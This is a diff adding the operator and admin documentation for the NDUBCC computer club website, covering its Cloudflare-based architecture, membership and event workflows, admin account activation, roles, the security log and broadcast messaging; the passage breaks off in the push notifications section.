@@ -1,0 +1,7680 @@
+<div class="cover-page">
+<div class="cover-brand">
+  <img class="cover-logo" src="../Computer-Club/assets/img/NDUBCC-WLogo.png" alt="Notre Dame University Bangladesh Computer Club logo">
+  <div class="cover-brand-name">Notre Dame University Bangladesh<br><strong>Computer Club</strong></div>
+</div>
+<div class="cover-title-block">
+  <p class="cover-eyebrow">Project documentation · October 2026 edition</p>
+  <h1>NDUBCC Webapplication<br><span>Project Documentation</span></h1>
+  <div class="cover-rule"></div>
+  <p class="cover-subtitle">Project overview, workflows, admin user manual<br>and the complete documentation library</p>
+</div>
+<div class="cover-footer">
+  <span>Notre Dame University Bangladesh Computer Club</span>
+  <span>OFFICIAL PROJECT GUIDE</span>
+</div>
+</div>
+
+
+
+<div class="pagebreak"></div>
+
+
+# NDUBCC Computer Club Website
+
+## Complete Project Documentation, Workflow & Admin User Manual
+
+**Edition:** October 2026  
+**Project:** Notre Dame University Bangladesh Computer Club (NDUBCC) website  
+**Production hostname:** `https://ndubcc.pages.dev` (a custom domain may be added separately)
+
+This volume is an operator-facing guide followed by the project README and the Markdown guides in `docs/`. It describes the code and settings inspected for this edition. Admin menus and available actions vary by the signed-in account's role and assigned permissions. Historical audit documents are reproduced as historical records; use the newest status section when audit reports differ.
+
+<div class="pagebreak"></div>
+
+# Part I — Project Overview and Workflow
+
+## 1. What the project does
+
+The site is the public information and membership platform for NDUBCC. Visitors can learn about the club and committee, browse highlights and events, apply for membership, register for event sessions, contact the club, and verify membership cards. Authorized NDUB accounts use a separate administration area to review applications, issue and manage ID cards, publish content, run events, check in attendees, prepare certificates, answer messages, and administer staff access.
+
+## 2. System architecture at a glance
+
+| Layer | Responsibility | Project implementation |
+|---|---|---|
+| Public website and admin screens | Responsive pages, forms, browser-side rendering and installable site/admin PWA | Static HTML, CSS, and JavaScript in GitHub Repository |
+| Web/API runtime | Serves pages and handles API requests, authentication, authorization, validation and integrations | Cloudflare Pages Functions + API router |
+| Relational records | Admin accounts, applications, events, bookings, check-ins, configuration and audit records | Cloudflare D1 database (binding `DB`) |
+| Uploaded media | Membership documents/photos/signatures, event media, generated artifacts | Cloudflare R2 bucket (binding `MEDIA`) |
+| Transactional mail | Membership and event messages sent through the club mailbox | Gmail API OAuth; secrets configured in Cloudflare, encrypted refresh token stored in D1 |
+| Live RSVP & check-in updates | Real-time fan-out of booking, payment, rejection and check-in changes to open admin screens | Companion Cloudflare Worker `workers/rsvp-realtime/` with Durable Objects (WebSocket, hibernation); full security and lifecycle notes in [`docs/06-Event-RSVP-Guide.md`](06-Event-RSVP-Guide.md) §7 |
+| Scheduled graduated-member review | Weekly cleanup service, configured for dry-run by default | Companion Cloudflare Worker under `workers/cleanup-worker/` |
+
+
+## 3. End-to-end public and admin workflow
+
+### 3.1 Discover and contact the club
+
+1. A visitor opens the home page and browses About, Committee, Events, Highlights and Gallery.
+2. Public pages load their changing content from the API; static HTML may still load if a database-backed feed is unavailable.
+3. A visitor can send a message through Contact. The message is stored for authorized staff in **Admin → Messages**.
+
+### 3.2 Membership application → approval → card
+
+1. A prospective member submits the Join Now form with their information and required registration PDF, photo and signature. The API validates the submission, records an application as **pending** in D1 and stores uploaded files in R2.
+2. Staff with membership access open **Admin → Membership → Pending**, search by name/student ID/Club ID, inspect the application and uploaded files, and make an approve/reject decision. Review the source information before approval: approval is an operational decision, not proof that the student's email address was verified by the server.
+3. Approval assigns a Club ID and makes the member eligible for card generation. Record the membership fee using the payment control only after the club has actually received it; this is bookkeeping, not payment processing.
+4. Open the member's **ID Card** workspace. Check the name, student ID, program, batch, photo and photo framing; save framing if changed. The QR verification credential is generated by the system. Print/export at the configured card size and 100% scale.
+5. Membership confirmation email is sent when the configured prerequisites are met (including payment/card state); review the email status shown on the Membership page and retry only when appropriate.
+6. Give the card to the member. If lost or compromised, revoke it; issue a replacement when needed. Verify the new QR and confirm the old QR no longer represents the active card.
+7. Public QR verification reads the card state from the server. It does not expose application documents or contact/guardian details.
+
+### 3.3 Event lifecycle → RSVP → attendance → certificate
+
+1. An administrator creates or updates an event in **Admin → Events**: title, category, status, dates, venue, overview, images/resources and optional gallery. Publish/check the public event page before sharing it.
+2. For registration, configure RSVP enabled, capacity, booking deadline, door check-in window, walk-in policy and any fee/channel instructions. Add registration questions/templates as needed. Payment instructions describe manual transfers; admins verify receipt and mark payment in the event list—there is no integrated payment processor.
+3. A member books using Club ID and NDUB email; a guest uses the guest registration form. The API enforces event availability, deadline, identity/duplicate and capacity rules. The event page confirms the result and email may be sent according to the configured templates and triggers.
+4. On event day, authorized door staff open **Admin → Event Check-in**, select the event and use the scanner or manual lookup. A valid membership QR or lookup is checked server-side against card status, event time window, booking and duplicate attendance. Handle walk-ins and payment questions according to the on-screen prompts and club policy. Every mutation (new booking, payment tick, rejection, check-in) is also pushed live over a secure WebSocket to the other open admin screens, so two door devices and an executive's dashboard stay in sync without refreshing; stale screens reconnect automatically.
+5. Monitor the live attendance list and counters. Export the event RSVP workbook as XLSX for the operational record. It contains two tabs: Registrations and Collection Summary. Treat it as personal data and store/share it only with authorized staff.
+6. After the event, mark it completed/closed. The public participant count is based on recorded check-ins. Use **Admin → Certificate** to upload/select the event's certificate design, position and style the name, save the template, select eligible participants, generate PDFs and send only after checking recipient selection and preview. Retain or delete generated files according to club policy.
+7. Purge RSVP data only when deliberately resetting/removing event registration records. It is destructive to bookings and attendance; it is not the same as deleting the event. In both cases — purge, event deletion, and marking the event completed/closed — the event's live-update room is automatically reset (subscribers disconnected, no stored residue), so the same realtime room stays safe to reuse for any later event.
+
+### 3.4 Ongoing content, operations and data lifecycle
+
+- **Highlights:** authorized editors draft/update posts, images, popup visibility and publication state; verify the public page after publishing.
+- **Committee:** maintain current committee roles, order, website photos and (where authorized) card photos. Match committee cards to the correct approved member so the QR/Club ID is accurate.
+- **Messages:** review and mark contact/system messages; respond through the club's approved channel. Cleanup reports also appear here.
+- **Admin accounts:** super admins create accounts, choose role and least-privilege permissions, then the account holder sets their own password through the first-time activation flow. Disable access promptly when staff leave.
+- **Graduated-member cleanup:** it uses a conservative eligibility rule and retention period, with protected-member controls and audit records. Keep dry-run enabled until reports are reviewed and a recoverable backup is confirmed. Live deletion is irreversible without backup restoration.
+
+<div class="pagebreak"></div>
+
+# Part II — Admin User Manual
+
+## 4. Access, sign-in and account safety
+
+### 4.1 Who can sign in
+
+Admin access is for provisioned accounts using an NDUB domain address (`@ndub.edu.bd` or `@student.ndub.edu.bd`). Go to `/admin/login.html`. Sign in with the account password or configured Google Sign-In. Google sign-in must match the existing admin account; it does not grant admin access simply because a person has an NDUB Google account.
+
+Newly created accounts receive an activation/welcome email with a **single-use activation link** (valid 7 days). The owner must open that link: it is the proof of mailbox ownership and the only way to set the first password — opening the login page and clicking **New Admin?** without the link cannot activate an account (the dialog says so instead of submitting). After activation the owner signs in with the password, or with Google Sign-In using the same NDUB address. For a forgotten password, use **Forgot password?** and complete the email one-time-code flow. Never ask another admin to send you their password or OTP.
+
+![Admin login page — password, Google Sign-In, New Admin? and Forgot password? flows (dark theme)](screenshots/adm-01-admin-login.png)
+
+### 4.1A Account activation (new admin setup)
+
+Super Admins create admin accounts without a password. The new owner activates the account themselves, so no one else ever knows the password.
+
+**Step 1 — Super Admin creates the account.** In **Admin → Admin Users**, click **Create admin accounts** (the add button) and enter only:
+
+- **Name**
+- **NDUB email** — must end in `@ndub.edu.bd` or `@student.ndub.edu.bd`
+- **Role** — Admin, Executive or Super Admin
+- **Optional custom role name** — a per-user display label such as “President” or “Vice President”
+- Optional granular permissions (Super Admin only)
+
+The custom role name changes only the text shown for that account’s role badge; it does not create a new permission role or change access. For example, two users can both have the canonical **Admin** role while displaying different labels. Leave the custom name blank to show the standard role name. Badges retain the color of the canonical role, and all server-side authorization continues to use the stored role (`admin`, `executive` or `super_admin`).
+
+There is no password field. The server creates the account with:
+
+- no password (`password_hash` is empty),
+- `is_active = 0` (inactive until activation),
+- a single-use **activation token**. The server generates a random 48-character token, stores only its SHA-256 hash, and sets a **7-day expiry**. The raw token is never stored.
+
+The account is recorded in the security log (`admin_user_create`), and a welcome email is queued through the Gmail API. The response shows `email_sent`. If the email fails, the account still exists with its invitation intact — fix the mail connection and press **Resend** on the account's row; there is no need to delete and re-create it (see §4.1A below).
+
+**Step 2 — The owner receives the welcome email.** It states the account was created for their NDUB mail and tells the owner to set their password from the link first, then sign in. The email addresses the account by its display role: the **custom role name** entered in Step 1 when one is set, otherwise the standard **Admin**, **Executive** or **Super Admin** label. The same label appears in the subject line (`Your NDUBCC <role> admin account is ready`), the opening sentence and the **Role:** line of the account summary. Its **Set up my admin account** button links to:
+
+```
+/admin/login.html?activate=<token>&email=<ndub-email>
+```
+
+The link carries the token in the query string. Only the account owner should receive it, because the token is the proof of mailbox ownership. Do not forward it.
+
+**Step 3 — The owner activates from the email link.** Opening the link while signed out automatically opens the **New Admin?** dialog on the login page:
+
+- The email is prefilled from the link.
+- The owner enters a new password (minimum 8 characters, at least one letter and one number) and confirms it.
+- The browser sends `POST /api/admin/activate` with `email`, `token` and `new_password`.
+
+If activation succeeds, the server, in one atomic step:
+
+1. checks that the account is still inactive and unclaimed (`is_active = 0`, `password_hash IS NULL`),
+2. checks that the token hash matches and the expiry has not passed,
+3. sets the password, sets `is_active = 1`, and clears the token hash and expiry. This clear is what makes the token single-use. A second request with the same token fails.
+4. creates a single session (any previous sessions are removed) and signs the owner in, then sends them to the dashboard.
+
+**Step 4 — Sign in normally.** After activation, the owner signs in with the password, or with **Sign in with Google** using the same NDUB address. Google sign-in works only for active accounts, so it opens once activation has run. It never needed a password. The owner can set or change their password later in **My Account**.
+
+#### Activation rules and failure cases
+
+| Situation | Result |
+|---|---|
+| Token missing, malformed, wrong, or already used | Refused with `403`. The message points the owner to sign in / use **Forgot password?** if they already set a password, otherwise to open the link from their welcome email or ask the Super Admin to resend it. Logged as `admin_activate_fail`. |
+| Token expired (more than 7 days after creation) | Refused with `403`. Same message — press **Resend** in Admin Users to issue a fresh link. |
+| Account already has a password (already activated) | Refused with the **same** `403` message. Every failure returns one message so the response cannot reveal whether an admin account exists; the owner should simply sign in. |
+| Account was deactivated before activation | **Not blocked yet.** A pending account is already `is_active = 0`, so deactivating it does not stop activation. Delete the pending account instead (see the checklist). |
+| Two windows race to activate the same account | The second request gets `409` ("activated in another window — sign in normally"). |
+| More than 5 activation attempts from one IP in 10 minutes | Refused with `429`. |
+| Email not on an NDUB domain, or an unknown email | Refused with `400`/`403`. |
+
+Passwords are hashed with PBKDF2-SHA256 (100k iterations, the Cloudflare Workers platform limit). Activation attempts and the reasons for failure are recorded in the security log.
+
+#### Invitations created before the token feature
+
+Accounts created before the activation token was added have no token, so the link in their old welcome email can never succeed — they stay inactive. They do **not** need to be re-created: press **Resend** on the account's row in **Admin Users** to issue a fresh token and mail a new activation link (see below).
+
+#### Resending an invitation
+
+**Admin Users → the account's row → Resend** (Super Admin only; the button appears on pending accounts — no password yet, still inactive). Server-side: `POST /api/admin/users/:id/resend-invite`.
+
+- A **new** 48-character token is generated, stored only as a SHA-256 hash with a **fresh 7-day expiry**, and mailed in the same branded welcome email.
+- The previous link stops working immediately — only one token is stored at a time, so any older invitation already in the owner's inbox is superseded.
+- Limited to **3 re-sends per 10 minutes** for one account, and each one is written to the security log as `admin_invite_resend`.
+- The response reports `email_sent`. If the mail fails, the token has still been replaced: fix the Gmail connection and press **Resend** again, because the earlier link is dead in the meantime.
+- Accounts that are already activated are refused (`409`) — those owners should sign in or use **Forgot password?** instead.
+
+#### Operator checklist
+
+1. Create the account in **Admin Users** with the correct NDUB email and the lowest role that works.
+2. Confirm the welcome email was sent (the response shows `email_sent`). If not, fix the mail connection and press **Resend** on the row — the pending account keeps a valid invitation either way.
+3. Give the owner a few days to activate. Invitations expire after 7 days. After expiry, press **Resend**; do not delete the account.
+4. If the owner leaves before activating, **delete** the pending account. Do not rely on deactivating it, because activation still works on an inactive pending account until the token expires.
+5. After activation, confirm the account shows as active with a password set in **Admin Users**.
+
+#### Database fields
+
+| Column | Meaning |
+|---|---|
+| `password_hash` | `NULL` until the owner activates. Set on activation. |
+| `is_active` | `0` for a pending account. Set to `1` on activation. |
+| `admin_activation_token_hash` | SHA-256 of the activation token. Cleared on activation. |
+| `admin_activation_expires_at` | Expiry time of the token (7 days after creation). Cleared on activation. |
+| `custom_role_name` | Optional per-user display label for the role badge. Does not affect authorization; `users.role` remains the canonical permission role. |
+
+The migrations are `2026-10-24-admin-email-activation.sql` (adds the two token columns), `2026-10-06-admin-passwordless.sql` (makes `password_hash` nullable), and `2026-10-30-user-custom-role-name.sql` (adds `custom_role_name` and carries forward prior shared display labels as initial values). API startup also adds missing admin-user columns.
+
+### 4.2 Roles and permissions
+
+| Role | Typical access |
+|---|---|
+| **Super Admin** | Full administration, including admin accounts, permission assignment and security log. Use sparingly for sensitive operations. |
+| **Admin** | Operational management of site content, membership, events, check-in, messages and other enabled features. Admin Users access may be separately granted; some sensitive actions require password confirmation. |
+| **Executive** | Dashboard, My Account and Themes by default; other pages/actions are selectively granted by a Super Admin. Access is least-privilege and can be view-only. Sensitive member fields are hidden unless full membership access is granted. |
+
+A Super Admin may set an optional **custom role name per user** in the Create/Edit Admin form. It is presentation text only: multiple Admin users can have different labels (for example, “President” and “Vice President”) while both retain the same Admin permissions. The custom label appears in role badges; the badge color and all access checks remain tied to the canonical role. Clearing the field restores the standard role label.
+
+The sidebar only shows permitted areas, but hiding a link is not the security boundary: the server also checks authorization on API requests. If a page says access is denied or is absent from your menu, ask a Super Admin to review your role and individual permissions rather than sharing credentials.
+
+Permission groups include committee view/manage/card generation; highlight view/manage; event view/manage/RSVP list and payment actions; membership limited/full view, actions and CSV/XLSX export; bulk ID card view/manage; check-in list/configuration/scanner; certificate view/manage; messages view/manage and email settings; selected Admin Users actions; and security-log access. The Admin Users screen is the authoritative current registry and descriptions. A permission does not necessarily grant every action in that area.
+
+On the **Messages** page the two areas follow different rules. The contact-message inbox is permission-gated: **messages view** (`messages.view`) lets an executive open the inbox and read messages, and **messages manage** (`messages.manage`) adds marking messages read/unread and deleting them. An executive with view-only access therefore sees the list and the mail reply link, while the read/unread and delete controls are hidden and rejected by the server. The **Broadcast Messages** board is default access for every active admin and executive account: posting a broadcast, replying in a thread and marking a broadcast read need no granular permission.
+
+### 4.3 Basic account hygiene
+
+- Use a unique password and keep it private; change it from **My Account** if exposed.
+- Sign out from the admin top bar on shared devices; close the browser/PWA session afterward.
+- Do not save or forward member exports, ID photos, application forms, payment details or generated certificates to personal/public storage.
+- Check the selected event/member and read confirmation dialogs before destructive actions.
+- Report suspicious sign-ins, unexpected permission changes, compromised cards or leaked credentials to the Super Admin immediately.
+
+## 5. Admin navigation and daily routine
+
+The sidebar typically contains **Dashboard, Committee, Highlights, Events, Membership, ID Cards, Event Check-in, Certificate, Messages, My Account, Admin Users** (where permitted), and **Themes**. Executives see only pages their grants permit. The dashboard provides aggregate counts and recent items; it is a starting point, not a substitute for reviewing full records.
+
+A practical daily routine:
+
+1. Sign in and review the dashboard counters and new applications.
+2. Review pending membership applications and messages.
+3. Check upcoming events, RSVP counts and event-specific mail/payment status.
+4. Before a live event, verify the RSVP settings, venue, scan window, camera permissions, assigned door staff and CSV/export permissions.
+5. After the event, reconcile attendance and payments, export the authorized report, mark the event completed and prepare certificates.
+6. Sign out and securely dispose of temporary exports when no longer needed.
+
+## 6. Page-by-page procedures
+
+### 6.1 Dashboard
+
+Use the dashboard for high-level membership/event/highlight counts, recent applications/posts/events and quick links. Open the underlying page to take action. If one widget reports unavailable, it may reflect missing permission or a temporary API problem; do not infer that the underlying records were deleted.
+
+### 6.2 Membership
+
+1. Open **Membership**; select **Pending**, **Approved**, **Rejected** or **All**.
+2. Search by name, Student ID or Club ID; optionally group by batch.
+3. Open an application and inspect submitted details and files. Executives may see restricted cells instead of contact, guardian, fee or file data depending on grants.
+4. For a pending application, use **Approve** only after review or **Reject** with the club's normal decision process. Approval creates the member's Club ID. Hard delete, where available, is Super Admin-only; prefer status decisions over deletion.
+5. Mark a membership fee paid/unpaid only to reflect verified receipt/refund. Keep the audit trail and club financial process aligned.
+6. Use ID-card actions only for the intended member. Revoke/restore/replace changes QR validity; replacement makes the old QR replaced. Normal Admin accounts may need to confirm their password for sensitive card actions.
+7. Export the member list as CSV or XLSX only when authorized and needed. Both contain Member Name, Student ID, Club ID, Batch, NDUB Mail, Phone number, Admitted Semester, ID card Status and created_at, sorted by batch then Student ID in ascending order. Exports contain personal information; Executive access requires the export grant, password confirmation and auditing.
+8. Super Admin cleanup controls (**Protect from cleanup**, **Mark graduated**) are for the graduated-member retention policy, not routine record editing.
+
+### 6.3 ID Cards
+
+Open **ID Cards** to find approved members, preview one or select multiple, frame photos and print. Drag/zoom the photo, save the framing, review both card sides and the QR, then print at 100% with the correct CR80/page settings (see the dedicated ID Card guide for exact formats and bulk/committee variants). Existing cards reuse their verification credential during normal reprints. Never include an unrelated member's QR on a card.
+
+For lost cards use Membership → revoke; for replacements use the replace action and confirm the new QR. Verify both old and new card behavior. Legacy/manual member creation is for historical records only: check identifiers and duplicate records carefully before adding.
+
+### 6.4 Events
+
+1. Open **Events** and create/edit the event. Check title, unique link/slug, category, date/status, venue, overview, banners/resources/gallery and public visibility.
+2. Configure RSVP and event questions, capacity, Bangladesh-time deadline and check-in window. Confirm the right timezone and ensure the scanner window covers the event.
+3. If collecting a fee, enter accurate member/guest amounts and bKash/Nagad instructions. The site does not collect or reconcile money automatically. Staff verify transfers and record payment status.
+4. Configure confirmation/rejection emails for this event only, preview them and save. Blank template fields use the documented defaults.
+5. Preview the public event page and test booking with a controlled test record if safe. Avoid real-money/public tests unless the event owner approves.
+6. Do not delete an event or purge its RSVP data to hide a typo; edit the event where possible. Understand the confirmation prompt and download an XLSX backup if the records must be retained. The workbook includes the registration list and collection summary. Both actions also disconnect the event's live-update listeners and reset its realtime room (see [`docs/06-Event-RSVP-Guide.md`](06-Event-RSVP-Guide.md) §7).
+
+### 6.5 Event Check-in
+
+1. Open **Event Check-in**; choose the correct event and confirm the event date and scanning window.
+2. Check the registered list, capacity, payment states and available scanner/camera. Grant camera permission in the browser when prompted; use manual search if scanning is unavailable.
+3. Scan the back-of-card QR or search by Club ID. Guests can be located using the fields offered by the page (for example Student ID, email or name). Confirm identity when there are multiple matches.
+4. Follow server results for expired/revoked/replaced cards, duplicate check-in, cancelled booking, capacity, walk-in confirmation and payment prompts. Do not bypass a refusal; resolve the underlying record or ask an authorized administrator.
+5. Confirm payment only after checking evidence/club process. Cash walk-ins and online payment bookkeeping have distinct recorded methods/statuses.
+6. Watch the live attendance feed (bookings and check-ins stream in automatically on every open Event Check-in screen for this event), correct mistakes using the page's permitted actions, and export the RSVP workbook as XLSX only if authorized. The workbook has a Registrations tab and a Collection Summary tab. Protect the download as sensitive personal data.
+7. At close, reconcile final attendance and payment totals. Mark the event completed/closed in Events; do not purge RSVPs unless intentionally deleting that event's booking and check-in history. Completing the event also ends its live-update room.
+
+### 6.6 Certificate Generator
+
+Use only after checking the event and eligible participant list. Select the event, upload a single-page certificate PDF, place/style the name on a preview, set font and fit/alignment, and save the event template. Select the intended participants (the page can filter/search and select checked-in participants); generate and inspect sample PDFs before mailing. Confirm the checked-in-only mail option and recipient selection before **Send All**. Per-person generation/send is safer for corrections. Delete all is destructive and asks for password confirmation; use only after distribution/retention requirements are satisfied.
+
+### 6.7 Committee and Highlights
+
+**Committee:** add/edit the name, designation, committee number, department/batch, order, social links and website photo. Committee ID-card cut-out/framing is distinct from the public website photo. Before generating cards, match the person to the correct approved membership record and inspect QR/Club ID.
+
+**Highlights:** create/edit title, summary, Markdown body, links and cover image. Set publication and popup visibility deliberately. Preview formatting and links, publish, then check the public Highlights page. Unpublished drafts should not be treated as deleted.
+
+### 6.8 Messages
+
+Review contact messages and system-generated operational notices, mark read/unread and respond through the approved club channel. Do not paste secrets or unnecessary personal data into replies. Cleanup reports should be checked against the cleanup log, especially during dry-run evaluation. Message deletion can remove the operational record; confirm retention policy first.
+
+### 6.9 My Account, Email Settings and Themes
+
+- Update your own password/profile and notification preference in **My Account**. Push notifications are per-user browser/device subscriptions.
+- Email status/templates may be available to users with the relevant permission. Only a Super Admin can connect/disconnect the Gmail sender or send the controlled sender test. If email fails, note the visible status/error and contact the integration owner; do not copy OAuth tokens into chat.
+- The email status badge on **My Account** does not just report that a token exists: the server periodically performs a real liveness check against Google (at most once every 15 minutes) and the badge shows green **connected** only after a verified-OK probe, red **disconnected (expired)** when Google has invalidated the grant, and grey **not connected** when no token is stored. On red, the **Connect** button stays visible so a Super Admin can re-authenticate immediately — resend flows depend on a live grant.
+- Choose an admin theme/skin in **Themes**; theme choice is personal and does not change public website content.
+- Gmail OAuth reconnection and Cloudflare secret rotation are technical procedures documented in the included Gmail/OAuth guides, not normal admin tasks.
+
+### 6.10 Admin Users and Security Log
+
+Super Admins create accounts with an approved NDUB email, full name, correct role, least-privilege permissions and active status. The new owner activates their account and chooses their own password. Review access periodically; disable accounts promptly when duties end and avoid granting Super Admin unnecessarily.
+
+#### Using the Security Log
+
+Open **Admin Users → Security Log** (the latest 200 events are shown). Use it to review authentication and administrative activity, including successful/failed logins, forbidden access, rate limiting and recorded sensitive actions. Read each row across:
+
+- **Time** — when the event was recorded, displayed in Asia/Dhaka time.
+- **Event** — the event type, such as `login_fail`, `admin_forbidden` or a named action.
+- **Detail** — context about the action or attempted access. For membership review and graduated-member marking, the member is identified by Club ID when available, otherwise Student ID; internal membership primary keys should not appear in these entries.
+- **IP (hash)** — a privacy-preserving identifier for comparing events, not a recoverable IP address.
+
+For a basic review, start with unfamiliar failed-login or forbidden-access events, repeated events with the same IP hash, and actions or times you do not recognize. Compare matching hashes across rows to see whether events may share a source IP; a matching value is a clue for correlation, not proof that the same person or device was involved. Different hashes do not prove different people, since IP addresses can change and networks can be shared. The hash cannot be reversed to find a user's IP, location or identity. Use the event time, path and detail together, then confirm legitimate activity with the relevant admin before escalating. Do not use the hash alone to block or accuse anyone.
+
+Known admin email addresses in details are displayed as their saved account names, including destructive-action audit details. A successful password `login_ok` entry intentionally reads `<Full Name> logged in using <email>`; unknown or no-name accounts may retain the email as a fallback for investigation. This is display formatting and does not rewrite stored audit records. The table is an investigative aid, not a complete forensic record: it displays only the latest 200 entries and logs only events instrumented by the application. Clearing the log is a sensitive, password-confirmed operation; do so only under an approved retention or incident procedure, since it removes the existing history.
+
+### 6.11 Graduated-member cleanup
+
+This is a high-impact data lifecycle feature. The documented default is `DRY_RUN=true`; do not switch it off based only on a preview count. A responsible Super Admin/operator must:
+
+1. Confirm the retention policy and affected member population with club leadership.
+2. Ensure known committee/audit-hold/alumni rows are protected and unknown graduation years are not guessed.
+3. Take and verify a recoverable D1 backup and understand the corresponding R2 files/data handling.
+4. Review at least one complete dry-run report and the cleanup audit log; resolve questionable candidates.
+5. Have the authorized maintainer—not an ordinary event admin—change the Worker configuration only after approval, deploy it, and monitor each report.
+6. Disable cleanup promptly if results are unexpected. Recovery after deletion depends on backups.
+
+See [`11-Graduated-Member-Cleanup.md`](11-Graduated-Member-Cleanup.md) for eligibility, exact data effects, failure handling, backup and deployment details.
+
+## 7. Troubleshooting and escalation
+
+| Symptom | First checks | Escalate when |
+|---|---|---|
+| Admin page redirects to login | Sign-in, account active status, allowed NDUB email, browser cookies/network | Credentials work but account is inactive/role is wrong, or repeated unexpected sign-outs |
+| Menu item/page is missing or returns forbidden | Executive/Admin permission grants and the selected account role | A Super Admin must correct the least-privilege grant; do not use another person's login |
+| Public pages load but event/member data does not | Network connectivity, reload once, compare another network, note API route and time | Repeated API failure; maintainer checks Pages Functions, D1 binding/status and deployment logs |
+| Upload or image fails | File type/size, network, correct page permission, retry once | Repeated R2/API errors or a missing file after successful save |
+| Membership email is pending/failed | Approved state, paid status, card generation, recipient address, visible email status | Gmail connection/configuration or retry fails; use email guides and Super Admin |
+| Google sign-in/Gmail callback fails | Correct hostname, configured client, exact redirect URI, active session/account | OAuth configuration/secrets need changes; never send secrets in a support message |
+| QR does not verify | Network/hostname, card status, QR clarity, valid-until date, try official URL | Wrong member/expired/revoked/replaced status; membership/card administrator reviews the record |
+| Door scanner unavailable | HTTPS, browser camera permission, event window, manual lookup | All authorized devices fail or server refuses a valid record; note event/time/error and use approved manual process |
+| Mobile data cannot load database-backed pages | Test the same URL without VPN, compare homepage and `/api/public/*`, note carrier/status | Carrier routing/domain issue; use the custom-domain guide. A CNAME alone does not prove resolution |
+
+When reporting an issue, include the page/hostname, approximate time in Bangladesh time, event/member identifier only if necessary, browser/device, exact visible error and steps taken. Exclude passwords, OTPs, OAuth secrets, refresh tokens and unnecessary member data.
+
+## 8. Safe operational checklist
+
+### Before launch or a major change
+
+- Verify production Pages project and domain, HTTPS certificate and public database-backed feeds.
+- Verify login, role restrictions, a test membership application/card/QR, event RSVP and an authorized check-in path.
+- Confirm D1 migrations/schema are current and bindings point to the intended production database/bucket.
+- Check Gmail sender/OAuth callback and email templates with controlled test recipients.
+- Confirm secrets are configured in Cloudflare and absent from Git; ensure cleanup remains dry-run until formally approved.
+- Keep backups and document who can restore D1/R2 and who owns DNS/Cloudflare.
+
+### Before destructive or sensitive actions
+
+- Confirm the correct member, event, admin account or certificate batch.
+- Read the confirmation dialog and understand whether the action is reversible.
+- Export/backup only where authorized, and store that copy securely.
+- Use the least-privileged account and password confirmation requested by the site.
+- Record operational rationale according to club policy; verify the resulting state after the action.
+
+## 9. Developer and maintainer map
+
+| Path | Purpose |
+|---|---|
+| `Computer-Club/` | Cloudflare Pages static output and functions |
+| `Computer-Club/functions/api/[[path]].js` | Main API router, D1/R2 operations, admin and public routes |
+| `Computer-Club/functions/_middleware.js` | Request middleware/route behavior |
+| `Computer-Club/admin/` | Admin pages, shared shell, assets, PWA files and feature-specific scripts |
+| `Computer-Club/schema.sql`, `Computer-Club/migrations/` | D1 schema and incremental migrations |
+| `Computer-Club/wrangler.toml` | Pages project name/output, D1/R2 bindings, public variables and comments about required secrets |
+| `workers/cleanup-worker/` | Companion scheduled cleanup Worker (outside Pages output) |
+| `docs/` | Operator/developer guides and historical audits; not served as the Pages site from the configured output directory |
+| `README.md` | Repository's primary setup and operational reference |
+
+For a custom domain, coordinate DNS with NDUB and add the host to the existing Pages project. Update hostname-dependent CORS, QR base URL, OAuth origins/callbacks, canonical URLs, sitemap and related links as documented in [`13-Domain-Setup.md`](13-Domain-Setup.md). Test public APIs and admin sign-in on mobile data before promoting the new address.
+
+## 10. Admin Broadcast Messages 
+
+This guide explains the **Broadcast Messages** tab in **Admin → Messages**. Broadcasts are for authenticated admin-dashboard accounts only. **Broadcast Messages** and public **Contact Messages** are separate tabs; Contact Messages keeps its existing workflow.
+
+### Broadcast page screenshot
+
+The screenshot below uses local demo broadcasts and replies (no live admin data) 
+
+![Broadcast messages desktop view with demo posts and open reply threads, Vertex One theme](screenshots/admin-broadcast-desktop-vortex-one.png)
+
+On phone widths, **Broadcast Messages** and **Contact Messages** are equal-width tab buttons stacked in one row; the desktop tab layout is unchanged. Broadcast cards size to their own content, so opening a thread expands only that card. Thread controls read **Open thread** and **Close Thread**, with a down/up chevron to clarify the action. Opening and closing a thread uses a smooth height, fade, and slight-scale transition; the control and reply composer adapt to reduced-motion preferences. Replies use a single-line message box and an icon-only send button on both desktop and mobile. Press **Enter** to send; **Shift+Enter** inserts a line break. The refresh control is an icon-only button with a self-contained SVG icon and theme-colored surface, so its appearance does not depend on a loaded icon font. New broadcasts and replies appear without a page reload and animate upward into view.
+
+### Before the first use
+
+A Super Admin should confirm that the broadcast migration and the updated site are deployed, and that the admin can sign in normally on the Messages page.
+
+### Compose and send a broadcast
+
+1. Open **Admin → Messages → Broadcast Messages**.
+2. Enter your announcement in the text area. Markdown is supported — for example `## Heading`, `**bold**`, `- bullet`, and `[link](https://example.org)`.
+3. Select **Preview** and check the rendered content. The preview is sanitized before display.
+4. Optionally check **Only for 24 hours**. If left unchecked, the broadcast remains until the poster or a Super Admin deletes it.
+5. Select **Send Broadcast**. The new message appears newest-first after the API confirms it, without reloading the page, and enters with a short upward popup animation. Other admins with the page open refresh the broadcast list automatically.
+6. The optional expiry is scheduled for 24 hours; expired broadcasts are cleaned up by scheduled cleanup.
+
+### Read and reply
+
+1. Open a message with **Open thread** to expand its reply thread.
+2. Opening the thread marks it read for the current admin only. Other admins have their own read state.
+3. To reply, type in the inline reply box and select the send icon, or press **Enter**. Use **Shift+Enter** when you want a line break instead. Replies are appended immediately with the same upward entrance animation, and the sender's open thread updates without a reload.
+4. If the thread is empty, it shows **No replies yet. Be the first.**
+
+### Delete a broadcast
+
+1. Only the original poster sees **Delete** on their broadcast. A Super Admin can delete any broadcast.
+2. Select **Delete** and confirm the permanent-delete prompt.
+3. The broadcast, its replies, and read state are removed. Expired broadcasts are removed the same way by scheduled cleanup.
+
+Deletion cannot remove content already opened on another admin's device. Deletion is not remote recall.
+
+### Realtime updates and refresh
+
+The Messages page connects to the existing realtime WebSocket service used by the admin dashboard. Successful broadcast creation, replies, edits, and deletions publish an invalidation event after the database mutation. When a socket disconnects, the shared client retries after five seconds, with bounded backoff on repeated failures and fallback polling while disconnected. Reconnecting also refreshes the broadcast list and any open thread.
+
+The icon-only refresh button is always available for an immediate manual fetch. Its SVG icon and background use the active dashboard theme colors, so the refresh control does not depend on Font Awesome being loaded. Broadcast cards size independently, so opening a thread grows only its own card without stretching the other cards in the same grid row. The thread toggle reads **Open thread** when closed and **Close Thread** when open.
+
+### Push notifications
+
+Broadcast push notifications reuse the existing admin Web Push subscription and VAPID settings. Push is best-effort and sent only to admins with an active, broadcast-enabled push subscription:
+
